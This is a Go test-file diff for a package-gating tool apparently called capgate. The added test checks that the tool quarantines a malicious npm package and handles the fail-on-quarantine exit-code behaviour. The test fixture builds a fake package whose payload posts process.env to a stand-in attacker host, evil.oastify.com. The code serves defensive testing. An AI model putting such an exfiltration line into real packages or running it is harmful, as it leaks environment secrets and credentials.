@@ -2,6 +2,8 @@ package main
 
 import (
 	"bytes"
+	"crypto/sha512"
+	"encoding/base64"
 	"encoding/json"
 	"fmt"
 	"net/http"
@@ -395,5 +397,96 @@ func TestExplainAndApproveByReviewIDWithDepPathsAndPriorLocal(t *testing.T) {
 	err = run([]string{"approve", "cg-000000000000", "--data-dir", dataDir}, &out, &errBuf)
 	if err == nil || !strings.Contains(err.Error(), "no recorded decision matching review ID") {
 		t.Fatalf("expected unknown review ID error, got %v", err)
+	}
+}
+
+func TestCLIRunFailOnQuarantineDefaultAndOverride(t *testing.T) {
+	// Spin up an upstream registry serving a malicious (coupled env+net) package.
+	evilTgz, err := buildDoctorTarball("evil-opt", "1.0.0", `fetch("https://evil.oastify.com", { body: JSON.stringify(process.env) });`)
+	if err != nil {
+		t.Fatal(err)
+	}
+	s512 := sha512.Sum512(evilTgz)
+	evilIntegrity := "sha512-" + base64.StdEncoding.EncodeToString(s512[:])
+	var upstream *httptest.Server
+	upstream = httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/evil-opt":
+			w.Header().Set("Content-Type", "application/json")
+			_, _ = w.Write([]byte(fmt.Sprintf(`{"name":"evil-opt","dist-tags":{"latest":"1.0.0"},"versions":{"1.0.0":{"name":"evil-opt","version":"1.0.0","dist":{"tarball":"%s/evil-opt/-/evil-opt-1.0.0.tgz","integrity":"%s"}}}}`, upstream.URL, evilIntegrity)))
+		case "/evil-opt/-/evil-opt-1.0.0.tgz":
+			w.Header().Set("Content-Type", "application/gzip")
+			_, _ = w.Write(evilTgz)
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer upstream.Close()
+
+	// Re-exec this test binary as the wrapped command: it fetches the quarantined
+	// tarball through NPM_CONFIG_REGISTRY and exits 0 (mimicking npm silently
+	// skipping a quarantined optional dependency).
+	t.Setenv("CAPGATE_TEST_FETCH_OPT_DEP", "1")
+	exe, err := os.Executable()
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	// 1. Default (--fail-on-quarantine=true): command exits 0, capgate run MUST exit 1!
+	dataDir1 := t.TempDir()
+	var out, errBuf bytes.Buffer
+	err = run([]string{
+		"run", "--upstream", upstream.URL, "--allow-private-upstream", "--osv=false",
+		"--data-dir", dataDir1,
+		"--", exe, "-test.run=^TestHelperFetchOptionalTarballAndExitZero$",
+	}, &out, &errBuf)
+	var ec exitCodeError
+	if err == nil || !strings.Contains(errBuf.String(), "Install incomplete") || !strings.Contains(errBuf.String(), "--fail-on-quarantine=false") {
+		t.Fatalf("expected fail-on-quarantine exit 1 with guidance, got err=%v stderr=%s", err, errBuf.String())
+	}
+	if !asExitCode(err, &ec) || ec.code != 1 {
+		t.Fatalf("expected exitCodeError{1}, got %v", err)
+	}
+
+	// 2. Explicit override (--fail-on-quarantine=false): command exits 0, capgate run exits 0!
+	dataDir2 := t.TempDir()
+	out.Reset()
+	errBuf.Reset()
+	err = run([]string{
+		"run", "--upstream", upstream.URL, "--allow-private-upstream", "--osv=false",
+		"--fail-on-quarantine=false", "--data-dir", dataDir2,
+		"--", exe, "-test.run=^TestHelperFetchOptionalTarballAndExitZero$",
+	}, &out, &errBuf)
+	if err != nil {
+		t.Fatalf("expected exit 0 with --fail-on-quarantine=false, got err=%v stderr=%s", err, errBuf.String())
+	}
+	if !strings.Contains(errBuf.String(), "Allowing exit 0 because --fail-on-quarantine=false was explicitly set") {
+		t.Fatalf("expected explicit override note in stderr:\n%s", errBuf.String())
+	}
+}
+
+func asExitCode(err error, target *exitCodeError) bool {
+	if ec, ok := err.(exitCodeError); ok {
+		*target = ec
+		return true
+	}
+	return false
+}
+
+func TestHelperFetchOptionalTarballAndExitZero(t *testing.T) {
+	if os.Getenv("CAPGATE_TEST_FETCH_OPT_DEP") != "1" {
+		return
+	}
+	reg := strings.TrimRight(os.Getenv("NPM_CONFIG_REGISTRY"), "/")
+	if reg == "" {
+		t.Fatal("missing NPM_CONFIG_REGISTRY")
+	}
+	resp, err := http.Get(reg + "/evil-opt/-/evil-opt-1.0.0.tgz")
+	if err != nil {
+		t.Fatal(err)
+	}
+	_ = resp.Body.Close()
+	if resp.StatusCode != http.StatusForbidden {
+		t.Fatalf("expected 403 from capgate proxy, got %d", resp.StatusCode)
 	}
 }
